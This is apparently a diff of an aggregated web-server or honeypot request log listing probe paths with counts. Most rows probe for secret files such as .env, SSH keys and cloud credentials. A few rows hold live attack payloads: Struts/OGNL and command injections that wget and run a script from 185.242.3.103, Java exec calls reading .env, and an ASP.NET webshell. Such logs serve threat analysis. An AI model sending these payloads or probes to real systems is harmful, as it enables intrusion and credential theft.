@@ -1,87 +1,97 @@
 count,method,path,unique_ips
-1778,GET,/,459
+1877,GET,/,510
 158,GET,/index.php,2
-135,GET,/favicon.ico,122
+154,GET,/favicon.ico,138
 91,GET,/download.php,1
 91,GET,/home.php,2
 91,GET,/read.php,1
 89,GET,/page.php,1
 88,GET,/view.php,1
-65,GET,/v1/models,5
-35,CONNECT,/443,14
+77,GET,/v1/models,5
+43,CONNECT,/443,16
+35,GET,/robots.txt,29
 35,POST,/cli,1
-31,GET,/robots.txt,25
-28,POST,/,14
-28,PRI,/*,28
-22,GET,/.env,12
-22,GET,/login,18
-22,GET,/openapi.json,21
+32,PRI,/*,31
+31,POST,/,15
+27,GET,/openapi.json,25
+25,GET,/.env,15
+25,GET,/login,20
 21,GET,/.git/config,18
 18,GET,/manager/html,3
+17,GET,/.well-known/security.txt,13
+16,GET,/geoserver/web/,15
+16,GET,/version,16
+15,GET,/api/,15
+15,GET,/index.html,14
+15,GET,/phpinfo.php,13
+15,GET,/phpmyadmin/,15
+14,GET,/.env.local,11
 14,GET,/.env.old,9
-14,GET,/.well-known/security.txt,10
-14,GET,/version,14
+14,GET,/.env.production,11
+14,GET,/.env.save,9
+14,GET,/cgi-bin/home.tcl,14
+14,GET,/info.php,13
+14,GET,/login.html,14
+14,GET,/login.jsp,13
+14,GET,/sitecore/login,14
+14,GET,/weblogin.cgi,14
+13,GET,/+CSCOE+/logon.html,13
 13,GET,/.env.backup,9
-13,GET,/.env.local,10
-13,GET,/.env.production,10
-13,GET,/.env.save,8
-13,GET,/api/,13
-13,GET,/geoserver/web/,13
-13,GET,/index.html,12
-13,GET,/info.php,12
-13,GET,/phpmyadmin/,13
-12,GET,/cgi-bin/home.tcl,12
-12,GET,/login.html,12
-12,GET,/login.jsp,11
-12,GET,/sitecore/login,12
-12,GET,/weblogin.cgi,12
-11,GET,/+CSCOE+/logon.html,11
+13,GET,/admin/index.html,13
+13,GET,/login.htm,13
+13,GET,/manage/account/login,13
+12,GET,/.env.bak,9
+12,GET,/cgi-bin/login.cgi,12
+12,GET,/remote/login,12
+12,GET,/web/,12
+12,GET,/webpages/login.html,12
 11,GET,/.aws/credentials,7
-11,GET,/.env.bak,8
-11,GET,/admin/index.html,11
+11,GET,/aaa9,11
+11,GET,/admin/login.asp,11
 11,GET,/config.json,8
-11,GET,/login.htm,11
-11,GET,/manage/account/login,11
-11,GET,/phpinfo.php,9
+11,GET,/doc/index.html,11
 11,GET,/sitemap.xml,7
+11,GET,/sse,11
 10,CONNECT,/80,2
 10,GET,/.aws/config,7
+10,GET,/.env.prod,7
 10,GET,/admin/,3
-10,GET,/cgi-bin/login.cgi,10
-10,GET,/remote/login,10
-10,GET,/web/,10
-10,GET,/webpages/login.html,10
-9,GET,/.env.prod,6
-9,GET,/aaa9,9
-9,GET,/admin/login.asp,9
-9,GET,/doc/index.html,9
-9,GET,/sse,9
-9,POST,/GponForm/diag_Form,8
-8,GET,/.env.development,8
+10,GET,/api/mcp,10
+10,GET,/backup/,8
+10,GET,/mcp,10
+10,GET,/mcp/,10
+10,POST,/GponForm/diag_Form,9
+9,GET,/.env.development,9
+9,GET,/debug/default/view,2
+9,GET,/developmentserver/metadatauploader,9
+9,GET,/webui/,8
+9,GET,/wp-config.php,8
+9,POST,/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php,4
 8,GET,/.git-credentials,8
 8,GET,/.htpasswd,7
 8,GET,/.npmrc,7
 8,GET,/.ssh/id_rsa,7
-8,GET,/api/mcp,8
+8,GET,/aab8,8
 8,GET,/app/config/parameters.yml,6
 8,GET,/application.yml,8
-8,GET,/backup/,6
+8,GET,/boaform/adminformLogout//boaform/admin/login.asp,8
+8,GET,/config.js,5
 8,GET,/config.php,6
-8,GET,/debug/default/view,1
-8,GET,/developmentserver/metadatauploader,8
-8,GET,/mcp,8
-8,GET,/mcp/,8
-8,GET,/webui/,8
-8,GET,/wp-config.php,7
+8,GET,/docs/ops/agent-runtime.md,6
+8,GET,/docs/ops/api-usage-policy.md,6
+8,GET,/docs/ops/inventory-exchange.md,6
 8,GET,/wp-config.php.bak,6
-8,POST,/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php,3
 7,GET,/.docker/config.json,3
 7,GET,/.git/HEAD,7
 7,GET,/.kube/config,6
 7,GET,/actuator/env,7
 7,GET,/application.properties,7
-7,GET,/config.js,4
+7,GET,/appsettings.json,7
+7,GET,/docs/security/pentest-2026-q3.html,6
+7,GET,/download/backup-archive.tar.gz,6
 7,GET,/phpinfo,5
+7,GET,/shell,7
+7,GET,/wiki/,6
 6,GET,/.env.production.local,3
 6,GET,/.env.staging,4
 6,GET,/.env.swp,2
@@ -89,17 +99,19 @@ count,method,path,unique_ips
 6,GET,/.git/index,6
 6,GET,/.netrc,6
 6,GET,/.ssh/id_ed25519,6
-6,GET,/aab8,6
+6,GET,/actuator/health,6
+6,GET,/api/.env,4
 6,GET,/api/session/properties,2
-6,GET,/appsettings.json,6
+6,GET,/app/.env,4
+6,GET,/backend/.env,4
 6,GET,/boaform/admin/formLogin,6
-6,GET,/boaform/adminformLogout//boaform/admin/login.asp,6
 6,GET,/cgi-bin/authLogin.cgi,6
 6,GET,/config.php.bak,2
 6,GET,/config/config.php,5
 6,GET,/config/database.php,6
 6,GET,/dump.sql,5
 6,GET,/login.asp,1
+6,GET,/media/.env,2
 6,POST,/forum/,1
 6,POST,/lib/phpunit/phpunit/src/Util/PHP/eval-stdin.php,2
 5,CONNECT,/51.222.140.50:443,1
@@ -108,36 +120,52 @@ count,method,path,unique_ips
 5,CONNECT,/7000,1
 5,GET,/.env.development.local,2
 5,GET,/.env.docker,5
+5,GET,/.env.example,3
 5,GET,/.env.test,3
 5,GET,/.git/logs/HEAD,5
 5,GET,/.travis.yml,3
 5,GET,/@vite/client,5
 5,GET,/HNAP1,5
 5,GET,/___proxy_subdomain_whm/login/,5
-5,GET,/actuator/health,5
+5,GET,/_profiler/phpinfo,2
 5,GET,/actuator/logfile,5
 5,GET,/admin/config.php,5
-5,GET,/api/.env,3
-5,GET,/app/.env,3
-5,GET,/backend/.env,3
+5,GET,/admin/v2/clusters,5
+5,GET,/api/v1/accounts/recovery,5
+5,GET,/api/v1/iam/roles,5
+5,GET,/api/v1/inventory,5
+5,GET,/api/v1/logs,5
+5,GET,/api/v1/vault/secrets,5
+5,GET,/autodiscover/autodiscover.xml,1
+5,GET,/aws.env,2
 5,GET,/backup/database.sql,5
+5,GET,/backup/erp-credentials-backup-2026.zip,4
+5,GET,/client/.env,3
+5,GET,/config/.env,3
 5,GET,/config/database.yml,5
 5,GET,/credentials.json,3
 5,GET,/database.sql,4
-5,GET,/docs/ops/agent-runtime.md,4
-5,GET,/docs/ops/api-usage-policy.md,4
-5,GET,/docs/ops/inventory-exchange.md,4
+5,GET,/docker-compose.yml,5
+5,GET,/docs/.env,2
+5,GET,/download/.env,2
 5,GET,/evox/about,5
+5,GET,/ews/exchange.asmx,1
+5,GET,/files/,4
 5,GET,/includes/config.php,5
-5,GET,/media/.env,1
+5,GET,/laravel/.env,3
 5,GET,/phpmyadmin,2
-5,GET,/shell,5
+5,GET,/player_api.php,5
+5,GET,/sendgrid.env,2
+5,GET,/site/.env,3
 5,GET,/solr/admin/cores,4
+5,GET,/src/.env,3
 5,GET,/terraform.tfstate,5
+5,GET,/web/.env,3
 5,GET,/webmail/,1
-5,GET,/wiki/,4
 5,GET,/wp-login.php,1
+5,GET,/zc,5
 5,POST,/___proxy_subdomain_whm/login/,5
+5,POST,/cgi-bin/luci/;stok=/locale,2
 5,POST,/sdk,5
 4,CONNECT,/172.67.140.99:443,1
 4,CONNECT,/172.67.140.99:80,1
@@ -145,7 +173,6 @@ count,method,path,unique_ips
 4,GET,/.docker/.env,2
 4,GET,/.env.dev,2
 4,GET,/.env.dist,2
-4,GET,/.env.example,2
 4,GET,/.env.live,1
 4,GET,/.env.test.local,2
 4,GET,/.env.uat,1
@@ -157,51 +184,54 @@ count,method,path,unique_ips
 4,GET,/.git/refs/heads/master,4
 4,GET,/.gitlab-ci.yml,3
 4,GET,/HNAP1/,2
-4,GET,/_profiler/phpinfo,1
 4,GET,/actuator/gateway/routes/pwn,1
+4,GET,/admin/.env,2
 4,GET,/admin/config.inc.php,1
-4,GET,/admin/v2/clusters,4
 4,GET,/api/.env.local,2
 4,GET,/api/config,3
 4,GET,/app/.env.local,2
-4,GET,/aws.env,1
+4,GET,/assets/.env,2
 4,GET,/backend/.env.local,2
 4,GET,/backup.sql,4
+4,GET,/backup/.env,3
+4,GET,/backup/README.txt,4
+4,GET,/beta/.env,2
+4,GET,/blog/.env,2
 4,GET,/cgi-bin/account_mgr.cgi,1
 4,GET,/cgi-bin/luci/;stok=/locale,2
 4,GET,/cgi-bin/syscmd,2
 4,GET,/cgit/,1
 4,GET,/cgit/cgit.cgi,1
-4,GET,/client/.env,2
-4,GET,/config/.env,2
 4,GET,/config/secrets.yml,3
+4,GET,/content/.env,2
+4,GET,/core/.env,2
+4,GET,/crm/.env,2
 4,GET,/debug/default/view.html,1
 4,GET,/docker-compose.yaml,4
-4,GET,/docker-compose.yml,4
-4,GET,/docs/security/pentest-2026-q3.html,4
-4,GET,/download/backup-archive.tar.gz,4
 4,GET,/enterprise/control/agent.php,1
-4,GET,/files/,3
 4,GET,/git/cgit/,1
 4,GET,/hudson,3
-4,GET,/laravel/.env,2
+4,GET,/library/.env,2
+4,GET,/local/.env,2
+4,GET,/login.cgi,4
+4,GET,/new/.env,2
+4,GET,/old/.env,2
 4,GET,/panel/,1
-4,GET,/player_api.php,4
 4,GET,/plesk/,1
 4,GET,/proc/self/environ,4
 4,GET,/public/.env,2
-4,GET,/sendgrid.env,1
 4,GET,/server/,1
 4,GET,/settings.py,2
-4,GET,/site/.env,2
 4,GET,/solr/admin/info/system,3
-4,GET,/src/.env,2
 4,GET,/terraform.tfstate.backup,4
+4,GET,/test.php,3
+4,GET,/v1/.env,2
+4,GET,/v2/.env,2
 4,GET,/v2/_catalog,3
 4,GET,/web.config,4
-4,GET,/web/.env,2
 4,GET,/web/debug/default/view,1
 4,GET,/webmail/roundcube/config/config.inc.php,1
+4,GET,/wp-config.php.backup,2
 4,GET,/wp-config.php.old,2
 4,GET,/wp-config.php~,2
 4,GET,/www/.env,2
@@ -209,7 +239,6 @@ count,method,path,unique_ips
 4,POST,/actuator/gateway/refresh,1
 4,POST,/app/rest/users/id:1/tokens/RPC2,1
 4,POST,/cgi-bin/luci/;stok=/local,1
-4,POST,/cgi-bin/luci/;stok=/locale,1
 4,POST,/cgi-bin/mainfunction.cgi/apmcfgupload,1
 4,POST,/goform/set_prohibiting,1
 4,POST,/goform/systemCommand,1
@@ -246,7 +275,6 @@ count,method,path,unique_ips
 3,GET,/admin-app/.env,1
 3,GET,/admin-console/,1
 3,GET,/admin.php,2
-3,GET,/admin/.env,1
 3,GET,/admin/.env.local,1
 3,GET,/admin/.env.production,1
 3,GET,/admin/.env.staging,1
@@ -256,34 +284,26 @@ count,method,path,unique_ips
 3,GET,/api/.env.production,1
 3,GET,/api/.env.staging,1
 3,GET,/api/tags,2
-3,GET,/api/v1/accounts/recovery,3
 3,GET,/api/v1/applications,1
-3,GET,/api/v1/iam/roles,3
-3,GET,/api/v1/inventory,3
-3,GET,/api/v1/logs,3
-3,GET,/api/v1/vault/secrets,3
+3,GET,/apis/.env,2
 3,GET,/app/.env.production,2
 3,GET,/app/config/.env,1
 3,GET,/apps/.env,1
 3,GET,/apps/mobile/.env.local,1
-3,GET,/assets/.env,1
 3,GET,/audio/.env,1
-3,GET,/autodiscover/autodiscover.xml,1
+3,GET,/back/.env,2
 3,GET,/backend/.env.production,1
 3,GET,/backend/.env.staging,1
-3,GET,/backup/.env,2
-3,GET,/backup/erp-credentials-backup-2026.zip,2
 3,GET,/base/.env,1
-3,GET,/beta/.env,1
 3,GET,/beta/.env.local,1
 3,GET,/beta/.env.production,1
 3,GET,/beta/.env.staging,1
 3,GET,/bitbucket-pipelines.yml,2
-3,GET,/blog/.env,1
 3,GET,/blogs/.env,1
 3,GET,/blue/.env,1
 3,GET,/catdv/api/info,1
 3,GET,/cgi-bin/.env,1
+3,GET,/cgi-bin/nas_sharing.cgi,2
 3,GET,/cgi-bin/php-cgi.exe,1
 3,GET,/conf/.env,2
 3,GET,/config.json.bak,1
@@ -296,10 +316,7 @@ count,method,path,unique_ips
 3,GET,/config/database.yml/v1/config.json,1
 3,GET,/config/secrets.yaml/src/keys.pem,1
 3,GET,/configuration.php,2
-3,GET,/content/.env,1
-3,GET,/core/.env,1
 3,GET,/core/app/.env,1
-3,GET,/crm/.env,1
 3,GET,/cron/.env,1
 3,GET,/cronlab/.env,1
 3,GET,/currentsetting.htm,1
@@ -310,30 +327,29 @@ count,method,path,unique_ips
 3,GET,/dbadmin,1
 3,GET,/deployment/.env.dist,1
 3,GET,/dev/.git/config,2
-3,GET,/docs/.env,1
-3,GET,/download/.env,1
+3,GET,/device.rsp,2
+3,GET,/docs/security/,2
+3,GET,/druid/index.html,3
 3,GET,/en/.env,1
 3,GET,/env/.env,1
 3,GET,/environments/dev/.env/data/config.json,1
 3,GET,/environments/test/.env/v2/.env,1
 3,GET,/etc/config/.env.production/v2/secrets.yaml,1
-3,GET,/ews/exchange.asmx,1
 3,GET,/exapi/.env,1
 3,GET,/ext-js/app/common/zld_product_spec.js,3
 3,GET,/favicon-32x32.png,3
 3,GET,/files/.env,1
 3,GET,/frontend/web/debug/default/view,1
+3,GET,/hachk.php,1
 3,GET,/health,2
+3,GET,/html/.env,3
 3,GET,/icons/../../../.env,1
 3,GET,/icons/.env,1
 3,GET,/invoker/JMXInvokerServlet,1
 3,GET,/jobs/,1
 3,GET,/lab/.env,1
 3,GET,/lib/.env,1
-3,GET,/library/.env,1
 3,GET,/license.txt,3
-3,GET,/local/.env,1
-3,GET,/login.cgi,3
 3,GET,/mail/,1
 3,GET,/main/.env,1
 3,GET,/myadmin,1
@@ -341,9 +357,7 @@ count,method,path,unique_ips
 3,GET,/nagios/,1
 3,GET,/nagiosxi/,1
 3,GET,/nagiosxi/api/v1/system/status,1
-3,GET,/new/.env,1
 3,GET,/newsite/.env,1
-3,GET,/old/.env,1
 3,GET,/php-cgi/php-cgi.exe,1
 3,GET,/phpmyadmin2,1
 3,GET,/pma,1
@@ -355,13 +369,14 @@ count,method,path,unique_ips
 3,GET,/saas/.env,1
 3,GET,/secrets.json,3
 3,GET,/security.txt,3
+3,GET,/server/.env,3
 3,GET,/service-account.json,2
+3,GET,/settings.json,3
 3,GET,/shared/.env,1
 3,GET,/sitemaps/.env,1
 3,GET,/sites/all/libraries/mailchimp/.env,1
 3,GET,/storage/.env,1
 3,GET,/storage/.env.local,1
-3,GET,/test.php,2
 3,GET,/testphpinfo.php,1
 3,GET,/tool/view/phpinfo.view.php,1
 3,GET,/tools/.env,1
@@ -369,22 +384,27 @@ count,method,path,unique_ips
 3,GET,/uploads/.env,1
 3,GET,/user/.env.staging,1
 3,GET,/v1,3
-3,GET,/v1/.env,1
-3,GET,/v2/.env,1
 3,GET,/vendor/.env,1
 3,GET,/web-console/,1
+3,GET,/wiki/credentials-241,3
+3,GET,/wiki/incident-2,3
+3,GET,/wiki/monitoring-604,3
+3,GET,/wiki/vpn-45,3
 3,GET,/wp-admin/.env,1
 3,GET,/wp-config.bak,2
 3,GET,/wp-config.old,2
-3,GET,/wp-config.php.backup,1
 3,GET,/wp-config.php.save,2
 3,GET,/wp-config.php.txt,1
 3,GET,/wp-config.prod.php.txt,1
 3,GET,/wp-content/.env,1
 3,GET,/wp-json,3
 3,GET,/zabbix/,1
-3,GET,/zc,3
+3,POST,/api/jobs/,2
+3,POST,/apply.cgi,2
+3,POST,/cgi-bin/mainfunction.cgi,2
 3,POST,/mcp,1
+3,POST,/template/aui/text-inline.vm,2
+3,POST,/user/register,2
 3,POST,/vendor/phpunit/src/Util/PHP/eval-stdin.php,1
 2,GET,"/${(#a=@org.apache.commons.io.IOUtils@toString(@java.lang.Runtime@getRuntime().exec(new java.lang.String[]{""/bin/sh"",""-c"",""wget -qO /tmp/l http://185.242.3.103/;sh /tmp/l""}).getInputStream(),""utf-8"")).(@com.opensymphony.webwork.ServletActionContext@getResponse().setHeader(""X-Cmd-Response"",#a))}/",1
 2,GET,/${@java.lang.Runtime@getRuntime().exec('cat ../.env').toString()}/.x,1
@@ -411,6 +431,10 @@ count,method,path,unique_ips
 2,GET,/.ssh/authorized_keys,2
 2,GET,/123.php,1
 2,GET,/@id/__vite-browser-external:NxTest,2
+2,GET,/Automation endpoint /,1
+2,GET,/Automation endpoint /docs/,1
+2,GET,/Automation endpoint /docs/ops/,1
+2,GET,/Automation endpoint /docs/security/,1
 2,GET,/Gemfile.lock,2
 2,GET,/HUNIV_migration/.env,1
 2,GET,/Hash/.env,1
@@ -457,7 +481,6 @@ count,method,path,unique_ips
 2,GET,/api/v1/totp/user-backup-code/../../license/keys-status/;wget -qO /tmp/l http://185.242.3.103/;sh /tmp/l;,1
 2,GET,/api/v1/version,2
 2,GET,/api/version,2
-2,GET,/apis/.env,1
 2,GET,/apis/.env.local,1
 2,GET,/apis/.env.production,1
 2,GET,/apis/.env.staging,1
@@ -470,16 +493,18 @@ count,method,path,unique_ips
 2,GET,/app/frontend/.env,1
 2,GET,/app1-static/.env,1
 2,GET,/app2-static/.env,1
+2,GET,/app_dev.php/_profiler/phpinfo,2
 2,GET,/app_dir/.env,1
 2,GET,/app_nginx_static_path/.env,1
+2,GET,/application/.env,2
 2,GET,/apps/client/.env,1
 2,GET,/asdf.php,1
 2,GET,/asset_img/.env,1
+2,GET,/assets/config.json,2
 2,GET,/aws-secret.yaml,1
 2,GET,/aws.yml,1
 2,GET,/awstats/.env,1
 2,GET,/back-end/app/.env,1
-2,GET,/back/.env,1
 2,GET,/backend/src/.env,1
 2,GET,/backendfinaltest/.env,1
 2,GET,/backup.tar.gz,2
@@ -494,7 +519,6 @@ count,method,path,unique_ips
 2,GET,/backup/.vscode/ftp-sync.json,1
 2,GET,/backup/.vscode/sftp.json,1
 2,GET,/backup/App_Config/ConnectionStrings.config,1
-2,GET,/backup/README.txt,2
 2,GET,/backup/config.yaml,1
 2,GET,/backup/db.sql,1
 2,GET,/backup/info.php,1
@@ -524,7 +548,6 @@ count,method,path,unique_ips
 2,GET,/cgi-bin/../../../etc/passwd,1
 2,GET,/cgi-bin/admin.cgi,1
 2,GET,/cgi-bin/luci/;stok=/expert/maintenance/diagnostic/nslookup,1
-2,GET,/cgi-bin/nas_sharing.cgi,1
 2,GET,/cgit.cgi,1
 2,GET,/ch2-mytodo/.env,1
 2,GET,/ch6-mytodo/.env,1
@@ -589,16 +612,19 @@ count,method,path,unique_ips
 2,GET,/dashboardadmin/info.php,1
 2,GET,/default.asp,1
 2,GET,/dev/phpinfo.php,1
-2,GET,/device.rsp,1
 2,GET,/docker-compose.override.yml,2
 2,GET,/docker/.env,2
+2,GET,/docs/,1
 2,GET,/docs/api-config.ini,1
+2,GET,/docs/ops/,1
+2,GET,/download/,1
+2,GET,/downloads/,2
 2,GET,/downloads/.ftpconfig,1
-2,GET,/druid/index.html,2
 2,GET,/dump.sh,1
 2,GET,/env.backup/,1
 2,GET,/firebase.json,1
 2,GET,/foo.php,1
+2,GET,/frontend/.env,2
 2,GET,/frontend/react-app/v1/.env,1
 2,GET,/frontend/vue/.env,1
 2,GET,/frontend_dev.php/$,1
@@ -610,11 +636,11 @@ count,method,path,unique_ips
 2,GET,/global.asax.old,1
 2,GET,/global.asax.tmp,1
 2,GET,/htdocs/.env,2
-2,GET,/html/.env,2
 2,GET,/i.php,1
 2,GET,/id_rsa,2
 2,GET,/index.jsp,2
 2,GET,/inf.php,1
+2,GET,/info,2
 2,GET,/info/info.php,1
 2,GET,/info/phpinfo,1
 2,GET,/info1.php,1
@@ -673,6 +699,7 @@ count,method,path,unique_ips
 2,GET,/projeto/api-config.ini,1
 2,GET,/projeto/config.yaml,1
 2,GET,/props,1
+2,GET,/pub/,2
 2,GET,/q.php,1
 2,GET,/rails/active_storage/blobs/,1
 2,GET,/resources/.git/config,1
@@ -680,17 +707,18 @@ count,method,path,unique_ips
 2,GET,/roundcube/,1
 2,GET,/sapi/debug/default/view,1
 2,GET,/secret/settings.json,1
-2,GET,/server/.env,2
+2,GET,/server.js,2
 2,GET,/server/.env.local,2
 2,GET,/server/config.json,1
 2,GET,/services/web.config,1
-2,GET,/settings.json,2
 2,GET,/settings.php.bak,1
 2,GET,/settings.php.old,1
 2,GET,/settings.php.swp,1
 2,GET,/settings/.gitlab-ci.yml,1
 2,GET,/settings/.vscode/ftp-sync.json,1
+2,GET,/setup.cgi,2
 2,GET,/setup.sql,1
+2,GET,/site.zip,2
 2,GET,/site/.ftpconfig,1
 2,GET,/site/web.config,1
 2,GET,/sites/.env,1
@@ -719,6 +747,7 @@ count,method,path,unique_ips
 2,GET,/testing.php,1
 2,GET,/testphp.php,1
 2,GET,/testphpinfo,1
+2,GET,/tos/index.php,2
 2,GET,/userRpm/WlanNetworkRpm.htm,1
 2,GET,/users,1
 2,GET,/vendor/.git/config,1
@@ -728,6 +757,8 @@ count,method,path,unique_ips
 2,GET,/web.config.tmp,1
 2,GET,/web/.env],1
 2,GET,/webui,1
+2,GET,/wiki/credentials-61,2
+2,GET,/wiki/onboarding-166,2
 2,GET,/wp-config,1
 2,GET,/wp-config - Copy.php,1
 2,GET,/wp-config copy.php,1
@@ -773,12 +804,11 @@ count,method,path,unique_ips
 2,GET,/~cats/php/info.php,1
 2,GET,/\ufeff/ruby/config.rb,1
 2,OPTIONS,/,2
+2,POST,/LAPI/V1.0/PTZ/CustomProtocal/Configuration,2
 2,POST,/RPC2_Login,1
 2,POST,/actuator/gateway/routes/pwn,1
-2,POST,/api/jobs/,1
 2,POST,/api/v1/validate/code,1
-2,POST,/apply.cgi,1
-2,POST,/cgi-bin/mainfunction.cgi,1
+2,POST,/cgi-bin/cstecgi.cgi,1
 2,POST,/cgi-bin/supervisor/Factory.cgi,1
 2,POST,/conf_mail.php,1
 2,POST,/dir.html,1
@@ -787,25 +817,27 @@ count,method,path,unique_ips
 2,POST,/hax,1
 2,POST,/hedwig.cgi,2
 2,POST,/hndUnblock.cgi,1
+2,POST,/index.php,2
+2,POST,/login,1
 2,POST,/loginok.html,1
 2,POST,/manager_dev_ping_t,1
 2,POST,/phpunit/phpunit/src/Util/PHP/eval-stdin.php,1
 2,POST,/protocol.csp,1
-2,POST,/template/aui/text-inline.vm,1
 2,POST,/tmUnblock.cgi,1
 2,POST,/ubus/,1
 2,POST,/upnp/control/WANIPConnection1,1
-2,POST,/user/register,1
 2,PUT,/SDK/webLanguage,1
 1,CONNECT,/104.21.40.244:443,1
 1,CONNECT,/104.21.40.244:80,1
 1,FXHH,/,1
 1,GET,/\x0d\x0aX-Injected-Header: crlftest,1
+1,GET,"/${(#a=@org.apache.commons.io.IOUtils@toString(@java.lang.Runtime@getRuntime().exec(""expr 45129 + 83742"").getInputStream(),""utf-8"")).(@com.opensymphony.webwork.ServletActionContext@getResponse().setHeader(""X-Cmd-Response"",#a))}/",1
 1,GET,/${@java.lang.Runtime@getRuntime().exec('cat .env').toString()}/.x,1
 1,GET,"/${@org.apache.commons.io.IOUtils@toString(@java.lang.Runtime@getRuntime().exec(""echo SMSTART; id; echo SMEND"").getInputStream())}/",1
 1,GET,"/(X(A))/ckpflj:”,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028Dim o=CreateObject(“WScript.Shell”).Exec(HttpContext.Current.Request.Headers(“X-Cmd”))\u2028r.Write(o.StdOut.ReadAll()):r.End\u2028End Sub\u2028Sub R(__ctrl)\u2028#Const P=1\u2028#EndIf\u2028'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..",1
 1,GET,/../../../.claude/.credentials.json,1
 1,GET,/../../.claude/.credentials.json,1
+1,GET,/../.env,1
 1,GET,/../.env-1,1
 1,GET,/../.env.session,1
 1,GET,/../.env.twilio,1
@@ -826,11 +858,15 @@ count,method,path,unique_ips
 1,GET,/../\ufeff/ruby/config.rb,1
 1,GET,/.ansible.cfg,1
 1,GET,/.appveyor.yml,1
+1,GET,/.aws/.env,1
 1,GET,/.azure/config,1
 1,GET,/.bash_history,1
+1,GET,/.bedrock/.env,1
 1,GET,/.claude.json,1
+1,GET,/.claude/.env,1
 1,GET,/.cloudflare/config.json,1
 1,GET,/.codex/auth.json,1
+1,GET,/.config.yaml,1
 1,GET,/.config/gcloud/application_default_credentials.json,1
 1,GET,/.config/gh/hosts.yml,1
 1,GET,/.digitalocean/config.yaml,1
@@ -859,6 +895,7 @@ count,method,path,unique_ips
 1,GET,/.env.prev,1
 1,GET,/.env.prod.local,1
 1,GET,/.env.project,1
+1,GET,/.env.save.1,1
 1,GET,/.env.saved,1
 1,GET,/.env.save~,1
 1,GET,/.env.session\x00,1
@@ -888,6 +925,7 @@ count,method,path,unique_ips
 1,GET,/.gitlab/config.yml,1
 1,GET,/.heroku/credentials,1
 1,GET,/.htpasswd~,1
+1,GET,/.json,1
 1,GET,/.kube/config.yaml,1
 1,GET,/.mongoshrc.js,1
 1,GET,/.pgpass,1
@@ -907,20 +945,69 @@ count,method,path,unique_ips
 1,GET,/.vscode/sftp.json,1
 1,GET,/.wp-config.php.swp,1
 1,GET,/.yarnrc,1
+1,GET,/1.0,1
+1,GET,/3.0.0,1
 1,GET,/3c5cd51b5fce,1
 1,GET,/3c5cd51b5fce:,1
 1,GET,/5q_6ic4op,1
 1,GET,/64011dfc3ad6.aspx,1
+1,GET,/9wdc651yurg7g2,1
 1,GET,/@fs/etc/passwd,1
+1,GET,/API/.env,1
 1,GET,/Account/Login,1
 1,GET,/App_Themes/Default/Images/favicon.ico,1
+1,GET,/Application/.env,1
 1,GET,/AppsHome.do,1
+1,GET,/Automation endpoint /.env,1
+1,GET,/Automation endpoint /.env.example,1
+1,GET,/Automation endpoint /docs/.env,1
+1,GET,/Automation endpoint /docs/.env.example,1
+1,GET,/Automation endpoint /docs/info.php,1
+1,GET,/Automation endpoint /docs/info/,1
+1,GET,/Automation endpoint /docs/ops/.env,1
+1,GET,/Automation endpoint /docs/ops/.env.example,1
+1,GET,/Automation endpoint /docs/ops/info.php,1
+1,GET,/Automation endpoint /docs/ops/info/,1
+1,GET,/Automation endpoint /docs/ops/inventory-exchange.md,1
+1,GET,/Automation endpoint /docs/ops/phpinfo.php,1
+1,GET,/Automation endpoint /docs/ops/phpinfo/,1
+1,GET,/Automation endpoint /docs/ops/sendgrid.env,1
+1,GET,/Automation endpoint /docs/ops/server.js,1
+1,GET,/Automation endpoint /docs/ops/settings.json,1
+1,GET,/Automation endpoint /docs/ops/test.php,1
+1,GET,/Automation endpoint /docs/phpinfo.php,1
+1,GET,/Automation endpoint /docs/phpinfo/,1
+1,GET,/Automation endpoint /docs/security/.env,1
+1,GET,/Automation endpoint /docs/security/.env.example,1
+1,GET,/Automation endpoint /docs/security/info.php,1
+1,GET,/Automation endpoint /docs/security/info/,1
+1,GET,/Automation endpoint /docs/security/pentest-2026-q3.html,1
+1,GET,/Automation endpoint /docs/security/phpinfo.php,1
+1,GET,/Automation endpoint /docs/security/phpinfo/,1
+1,GET,/Automation endpoint /docs/security/sendgrid.env,1
+1,GET,/Automation endpoint /docs/security/server.js,1
+1,GET,/Automation endpoint /docs/security/settings.json,1
+1,GET,/Automation endpoint /docs/security/test.php,1
+1,GET,/Automation endpoint /docs/sendgrid.env,1
+1,GET,/Automation endpoint /docs/server.js,1
+1,GET,/Automation endpoint /docs/settings.json,1
+1,GET,/Automation endpoint /docs/test.php,1
+1,GET,/Automation endpoint /info.php,1
+1,GET,/Automation endpoint /info/,1
+1,GET,/Automation endpoint /phpinfo.php,1
+1,GET,/Automation endpoint /phpinfo/,1
+1,GET,/Automation endpoint /sendgrid.env,1
+1,GET,/Automation endpoint /server.js,1
+1,GET,/Automation endpoint /settings.json,1
+1,GET,/Automation endpoint /test.php,1
 1,GET,/CFIDE/componentutils/,1
 1,GET,/CHANGELOG.txt,1
 1,GET,/Dockerfile,1
 1,GET,/File/PHP/info.php,1
 1,GET,/Gemfile,1
 1,GET,/IPCamDesc.xml,1
+1,GET,/Kestrel Industrial Supply Ltd. automation API,1
+1,GET,/Login3g498.cgi,1
 1,GET,/META-INF/,1
 1,GET,/META-INF/context.xml,1
 1,GET,/META-INF/persistence.xml,1
@@ -929,6 +1016,7 @@ count,method,path,unique_ips
 1,GET,/Modix/ClientApp/.env\x00,1
 1,GET,/OA_HTML/AppsLocalLogin.jsp,1
 1,GET,/PHPConf.php,1
+1,GET,/PictureCatch.cgi,1
 1,GET,/Pipfile,1
 1,GET,/Procfile,1
 1,GET,/Properties/launchSettings.json,1
@@ -981,6 +1069,7 @@ count,method,path,unique_ips
 1,GET,/admins/old_phpinfo.php,1
 1,GET,/agc/vicidial.php,1
 1,GET,/agent/vicidial.php,1
+1,GET,/ak674qwwaoq,1
 1,GET,/allversions,1
 1,GET,/am_bin/amlogin,1
 1,GET,/angular.js,1
@@ -1007,6 +1096,7 @@ count,method,path,unique_ips
 1,GET,/api/settings,1
 1,GET,/api/status,1
 1,GET,/api/system/status,1
+1,GET,/api/test,1
 1,GET,/api/v1.0/environment,1
 1,GET,/api/v1/check-version,1
 1,GET,/api/v1/cluster/summary,1
@@ -1015,6 +1105,7 @@ count,method,path,unique_ips
 1,GET,/api/v1/namespaces,1
 1,GET,/api/v1/secrets,1
 1,GET,/api/v2.0/systeminfo,1
